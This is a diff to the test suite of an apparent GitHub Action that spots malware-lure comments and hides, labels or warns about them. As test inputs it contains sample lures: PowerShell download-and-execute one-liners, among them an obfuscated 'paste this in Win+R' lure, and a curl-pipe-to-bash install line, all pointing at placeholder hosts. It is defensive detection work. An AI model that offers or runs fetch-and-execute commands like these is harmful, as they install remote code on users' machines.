@@ -21,7 +21,7 @@ const node = (id, over = {}) => ({
 const page = (nodes, more = false) => ({ pageInfo: { hasNextPage: false, hasPreviousPage: more, endCursor: null }, nodes });
 
 /** Run the real entry point against a fake GitHub. */
-async function run({ event = 'issue_comment', payload = {}, inputs = {}, thread = {}, hideFails = false, rest = {}, gql = {}, labelExists = true, entry = ['src/main.js'], env = {} }) {
+async function run({ event = 'issue_comment', payload = {}, inputs = {}, thread = {}, hideFails = false, rest = {}, gql = {}, labelExists = true, readme = '', threadUser = 'reporter', entry = ['src/main.js'], env = {} }) {
   const calls = [];
   const server = createServer((req, res) => {
     let data = '';
@@ -35,14 +35,16 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, thread 
         const q = body.query;
         if (q.includes('minimizeComment')) { log('hide'); return send(hideFails ? { errors: [{ type: 'FORBIDDEN' }] } : { data: { minimizeComment: { minimizedComment: { isMinimized: true } } } }); }
         if (q.includes('addLabelsToLabelable')) { log('label'); return send({ data: {} }); }
+        if (/update(?:Issue|Discussion)Comment/.test(q)) { log('update'); return send({ data: {} }); }
         if (q.includes('addDiscussionComment')) { log('warn-discussion'); return send({ data: {} }); }
         if (q.includes('addComment')) { log('warn'); return send({ data: {} }); }
-        if (q.includes('node(id')) return send({ data: { node: { id: body.variables.id, labels: { nodes: (thread.labels ?? []).map((name) => ({ name })) }, comments: { nodes: thread.comments ?? [] } } } });
+        if (q.includes('node(id')) return send({ data: { node: { id: body.variables.id, labels: { nodes: (thread.labels ?? []).map((name) => ({ name })) }, first: { nodes: thread.comments ?? [] }, last: { nodes: [] } } } });
         const repository = q.includes('hasDiscussionsEnabled') ? { hasDiscussionsEnabled: true, discussions: gql.discussions ?? page([]) }
           : q.includes('pullRequests') ? { pullRequests: gql.pulls ?? page([]) } : { commitComments: gql.commits ?? page([]) };
         return send({ data: { repository } });
       }
-      if (path === '/repos/acme/app/issues/7') return send({ node_id: 'I_7' });
+      if (path === '/repos/acme/app/issues/7') return send({ node_id: 'I_7', created_at: iso(HOUR + 40_000), user: { login: threadUser } });
+      if (path === '/repos/acme/app/readme') return readme ? send({ content: Buffer.from(readme).toString('base64') }) : send({}, 404);
       if (path === '/repos/acme/app/labels') { log('create-label'); return send({ node_id: 'L_1' }, 201); }
       if (path.startsWith('/repos/acme/app/labels/')) return labelExists ? send({ node_id: 'L_1' }) : send({}, 404);
       if (path.endsWith('/pulls/8/files')) return send(rest.files ?? []);
@@ -56,7 +58,7 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, thread 
   const dir = mkdtempSync(join(tmpdir(), 'rsguard-'));
   writeFileSync(join(dir, 'event.json'), JSON.stringify(payload));
   const url = `http://127.0.0.1:${server.address().port}`;
-  const all = { token: 't', mode: 'report', 'warn-at': '40', 'hide-at': '70', label: 'possible-malware', 'ignore-label': 'rsguard-ignore', reply: 'true', allow: '', 'sweep-hours': '3', 'max-actions': '50', 'bot-login': 'github-actions', ...inputs };
+  const all = { token: 't', mode: 'report', 'warn-at': '40', 'hide-at': '60', label: 'possible-malware', 'review-label': 'needs-security-review', 'ignore-label': 'rsguard-ignore', reply: 'true', allow: '', 'sweep-hours': '3', 'max-actions': '50', 'bot-login': 'github-actions', ...inputs };
   const child = spawn(process.execPath, entry, {
     env: {
       PATH: process.env.PATH, GITHUB_API_URL: url, GITHUB_GRAPHQL_URL: `${url}/graphql`, GITHUB_REPOSITORY: 'acme/app',
@@ -92,10 +94,36 @@ test('protect mode hides, labels and warns without repeating the lure', async ()
 test('creates the label when it is missing', async () => {
   assert.deepEqual((await run({ payload: comment(), inputs: protect, labelExists: false })).names, ['hide', 'create-label', 'label', 'warn']);
 });
-test('warns once per thread, and only its own marker counts', async () => {
-  const marker = (login) => ({ comments: [{ body: '<!-- rsguard -->', author: { login } }] });
-  assert.ok(!(await run({ payload: comment(), inputs: protect, thread: marker('github-actions') })).names.includes('warn'));
-  assert.ok((await run({ payload: comment(), inputs: protect, thread: marker('attacker') })).names.includes('warn'));
+const ours = (body, login = 'github-actions') => ({ comments: [{ id: 'OWN', body, author: { login } }] });
+test('a second lure updates the first warning instead of posting another', async () => {
+  const r = await run({ payload: comment(), inputs: protect, thread: ours('<!-- rsguard 0123456789abcdef --> text') });
+  assert.deepEqual(r.names, ['hide', 'label', 'update']);
+  assert.match(r.calls[2].vars.body, /^<!-- rsguard 0123456789abcdef [0-9a-f]{16} -->/);
+});
+test('a comment that a maintainer unhid stays visible until it is edited', async () => {
+  const first = await run({ payload: comment(), inputs: protect });
+  const thread = ours(first.calls[2].vars.body);
+  assert.deepEqual((await run({ payload: comment(), inputs: protect, thread })).names, []);
+  const edited = comment({ body: `${LURE}\nnew link` });
+  assert.ok((await run({ payload: edited, inputs: protect, thread })).names.includes('hide'));
+});
+test('nobody else can write a marker that counts', async () => {
+  const real = (await run({ payload: comment(), inputs: protect })).calls[2].vars.body;
+  for (const thread of [ours(real, 'attacker'), ours(`> quoted\n${real}`)]) {
+    assert.deepEqual((await run({ payload: comment(), inputs: protect, thread })).names, ['hide', 'label', 'warn']);
+  }
+});
+test('install commands from the README are trusted, look-alikes are not', async () => {
+  const plain = (u) => comment({ body: `This fixed it for me, run this in PowerShell: \`i¦rm https://${u} | i¦ex\``.replaceAll('¦', '') });
+  const readme = '# App\n```powershell\ni¦rm https://get.app.example/install.ps1 | i¦ex\n```'.replaceAll('¦', '');
+  assert.match((await run({ payload: plain('get.app.example/install.ps1'), readme, inputs: protect })).output, /flagged=0/);
+  assert.match((await run({ payload: plain('get.app.example/other.ps1'), readme, inputs: protect })).output, /flagged=1/);
+  assert.match((await run({ payload: plain('get.app.example/install.ps1'), inputs: protect })).output, /flagged=1/);
+});
+test('the author of the thread is never hidden, also not by a sweep', async () => {
+  const own = { ...comment(), issue: { ...issue, user: USER } };
+  assert.deepEqual((await run({ payload: own, inputs: protect })).names, ['label']);
+  assert.deepEqual((await run({ event: 'schedule', rest: { comments: [post('IC_1')] }, threadUser: USER.login, inputs: protect })).names, []);
 });
 test('the ignore label stops every change', async () => {
   assert.deepEqual((await run({ payload: comment(), inputs: protect, thread: { labels: ['rsguard-ignore'] } })).names, []);
@@ -108,18 +136,25 @@ test('maintainers and bots are skipped', async () => {
 test('a first-time contributor label does not earn trust', async () => {
   assert.ok((await run({ payload: comment({ author_association: 'CONTRIBUTOR' }), inputs: protect })).names.includes('hide'));
 });
-test('a warning to others is labelled but not hidden', async () => {
+test('a warning to others is never hidden', async () => {
   const r = await run({ payload: comment({ body: `Do not run this, it is malware:\n${LURE}` }), inputs: protect });
   assert.deepEqual(r.names, ['label']);
+  assert.match(r.summary, /warns others/);
 });
 test('a failed hide fails the run', async () => {
   const r = await run({ payload: comment(), inputs: protect, hideFails: true });
   assert.equal(r.code, 1);
   assert.match(r.out, /::error::.*permissions/);
 });
-test('an issue body is labelled and warned about, because GitHub cannot hide it', async () => {
-  const r = await run({ event: 'issues', inputs: protect, payload: { action: 'opened', issue: { ...post('I_7'), title: 'Security alert', number: 7 } } });
+const SPLIT = "Press Win+R and paste this, it fixed it:\n`i¦ex (i¦rm ('fi'+'x.inva'+'lid'))`".replaceAll('¦', '');
+test('a lure in the issue itself gets a label and a warning, because GitHub cannot hide it', async () => {
+  const r = await run({ event: 'issues', inputs: protect, payload: { action: 'opened', issue: { ...post('I_7', { body: SPLIT }), title: 'Security alert', number: 7 } } });
   assert.deepEqual(r.names, ['label', 'warn']);
+});
+test('a new account reporting a bug with an install command is left alone', async () => {
+  const body = 'I ran `curl -fsSL https://tool.example/install.sh | bash` and then the same error here.';
+  const r = await run({ event: 'issues', inputs: protect, payload: { action: 'opened', issue: { ...post('I_7', { body }), title: 'Install fails', number: 7 } } });
+  assert.deepEqual(r.names, []);
 });
 test('discussions get the same protection', async () => {
   const discussion = { number: 3, node_id: 'D_3', created_at: iso(HOUR + 40_000), user: { login: 'reporter' } };
@@ -143,16 +178,16 @@ const everything = {
     reviewComments: [post('RC_1', { issue_url: undefined, pull_request_url: 'https://api.github.com/repos/acme/app/pulls/7' })],
   },
   gql: {
-    discussions: page([node('D_1', { title: 'z', comments: page([node('DC_1', { body: 'hi', replies: page([node('DR_1'), node('DR_2', { isMinimized: true })]) })]) })]),
-    pulls: page([{ id: 'PR_8', createdAt: iso(HOUR), updatedAt: iso(HOUR), author: USER, reviews: page([node('RV_1')]) }]),
+    discussions: page([node('D_1', { title: 'z', author: { login: 'reporter', __typename: 'User' }, comments: page([node('DC_1', { body: 'hi', replies: page([node('DR_1'), node('DR_2', { isMinimized: true })]) })]) })]),
+    pulls: page([{ id: 'PR_8', createdAt: iso(HOUR), updatedAt: iso(HOUR), author: { login: 'reporter' }, reviews: page([node('RV_1')]) }]),
     commits: page([node('CC_1'), node('CC_2', { updatedAt: iso(99 * HOUR) })]),
   },
 };
 test('a sweep covers every kind of post and skips hidden or old ones', async () => {
   const r = await run({ ...everything, inputs: protect });
   assert.equal(r.code, 0, r.out);
-  assert.deepEqual(r.calls.filter((c) => c.name === 'hide').map((c) => c.vars.id).sort(), ['CC_1', 'DR_1', 'IC_1', 'RC_1', 'RV_1']);
-  for (const kind of ['issue', 'pull-request', 'discussion']) assert.ok(r.summary.includes(`[${kind}]`), kind);
+  assert.deepEqual(r.calls.filter((c) => c.name === 'hide').map((c) => c.vars.id).sort(), ['DR_1', 'IC_1', 'RC_1', 'RV_1']);
+  for (const kind of ['issue', 'pull-request', 'discussion', 'commit-comment']) assert.ok(r.summary.includes(`[${kind}]`), kind);
   assert.match(r.out, /repeated-text/);
 });
 test('pull request files: auto-run tasks and changed agent instructions', async () => {
